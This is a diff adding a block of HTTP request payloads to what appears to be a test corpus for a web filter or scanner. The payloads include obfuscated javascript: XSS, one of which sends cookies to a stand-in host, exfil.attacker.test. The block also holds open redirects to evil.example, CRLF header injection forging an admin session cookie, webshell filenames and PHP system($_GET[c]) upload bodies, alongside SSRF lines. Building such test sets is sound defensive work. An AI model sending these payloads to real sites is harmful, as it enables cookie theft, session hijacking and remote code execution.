@@ -6045,3 +6045,53 @@ POST /fetch header="Content-Type: application/json" body="{\"host\":\"192.168.1.
 POST /fetch header="Content-Type: application/json" body="{\"endpoint\":\"[::1]:6379\"}"
 POST /fetch header="Content-Type: application/json" body="{\"url\":\"0x7f000001\"}"
 POST /fetch header="Content-Type: application/json" body="{\"callback\":\"2130706433\"}"
+
+# --- Shannon 2026-12-13 follow-up: control-byte/HTML-entity obfuscated
+#     javascript:/vbscript: URIs, bracket-notation DOM sinks, slash-less open
+#     redirects and redirect-parameter CRLF injection, JSON upload filenames,
+#     GET /upload executable query filenames, and PHP code/webshell bodies. ---
+GET /search?q=%3Ca%20href%3D%22java%26%239%3Bscript%3Aalert(1)%22%3Eclick%3C/a%3E
+GET /search?q=java%26%239%3Bscript%3Aalert(1)
+GET /search?q=java%26%23x09%3Bscript%3Aalert(1)
+GET /search?q=java%26%2310%3Bscript%3Aalert(1)
+GET /search?q=java%26%2313%3Bscript%3Aalert(1)
+GET /search?q=java%26%239script%3Aalert(1)
+GET /search?q=java%26Tab%3Bscript%3Aalert(1)
+GET /search?q=java%26NewLine%3Bscript%3Aalert(1)
+GET /redirect?next=java%09script:alert(1)
+GET /search?q=vb%09script:msgbox(1)
+POST /search header="Content-Type: application/x-www-form-urlencoded" body="q=%3Ca%20href%3D%22java%26%239%3Bscript%3Anew%20Image%28%29.src%3D%27http%3A%2F%2Fexfil.attacker.test%3A9999%2F%3Fc%3D%27%2Bdocument%5B%27cookie%27%5D%3Bvoid%200%22%3Ex%3C%2Fa%3E"
+POST /api/comment header="Content-Type: application/json" body="{\"html\":\"<a href=\\\"java&#9;script:alert(1)\\\">x</a>\"}"
+GET /profile header="Referer: java%09script:alert(1)"
+GET /profile header="Cookie: theme=java%09script:alert(1)"
+GET /search?q=document%5B%27cookie%27%5D
+GET /search?q=document%5B%22domain%22%5D
+GET /search?q=window%5B%27location%27%5D
+POST /api/comment header="Content-Type: application/json" body="{\"expr\":\"document[\\\"write\\\"]('x')\"}"
+GET /profile header="Cookie: expr=document['cookie']"
+GET /redirect?next=https:evil.example
+GET /redirect?next=http:172.23.0.3:9999/victim-landing-poc
+GET /redirect?return_to=https:attacker.test/landing
+GET /redirect?goto=ftps:files.attacker.test/payload
+POST /redirect header="Content-Type: application/json" body="{\"next\":\"https:evil.example\"}"
+POST /redirect header="Content-Type: application/x-www-form-urlencoded" body="next=https%3Aevil.example"
+GET /login header="Cookie: a=1;next=https:evil.example"
+POST /redirect?next=/ok header="Content-Type: application/json" body="{\"next\":\"/ok\\u000d\\u000aX-Injected: yes\"}"
+POST /redirect?next=/ok header="Content-Type: application/json" body="{\"next\":\"/ok\\u000d\\u000a\\u0053et-Cookie: \\u0073ession=admin; Path=/\"}"
+POST /redirect header="Content-Type: application/x-www-form-urlencoded" body="next=%2Fok%0d%0aSet-Cookie%3A+session%3Dadmin"
+POST /upload header="Content-Type: application/json" body="{\"filename\":\"shell.php\"}"
+POST /upload header="Content-Type: application/json" body="{\"fileName\":\"shell.py\"}"
+PUT /api/files header="Content-Type: application/json" body="{\"file_name\":\"run.sh\"}"
+POST /upload header="Content-Type: application/json" body="{\"filename\":\"shell.php.jpg\"}"
+POST /upload header="Content-Type: application/json" body="{\"filename\":\".htaccess\"}"
+GET /upload?filename=shell.php
+GET /upload?filename=shell.PHP
+GET /upload?filename=shell.py
+GET /uploads?filename=run.sh
+GET /api/upload?filename*=UTF-8''shell.rb
+POST /upload header="Content-Type: application/x-www-form-urlencoded" body="filename=img.png&content=%3C%3Fphp+system%28%24_GET%5Bc%5D%29%3B+%3F%3E"
+POST /upload header="Content-Type: application/x-www-form-urlencoded" body="data=<?php echo 1; ?>"
+POST /upload header="Content-Type: application/x-www-form-urlencoded" body="data=<?PHP echo 1; ?>"
+POST /upload header="Content-Type: application/x-www-form-urlencoded" body="data=<?=system($_GET[c])?>"
+POST /upload header="Content-Type: application/json" body="{\"content\":\"<?php phpinfo(); ?>\"}"
+GET /search?q=%3C%3Fphp+system%28%24_GET%5Bc%5D%29%3B%3F%3E
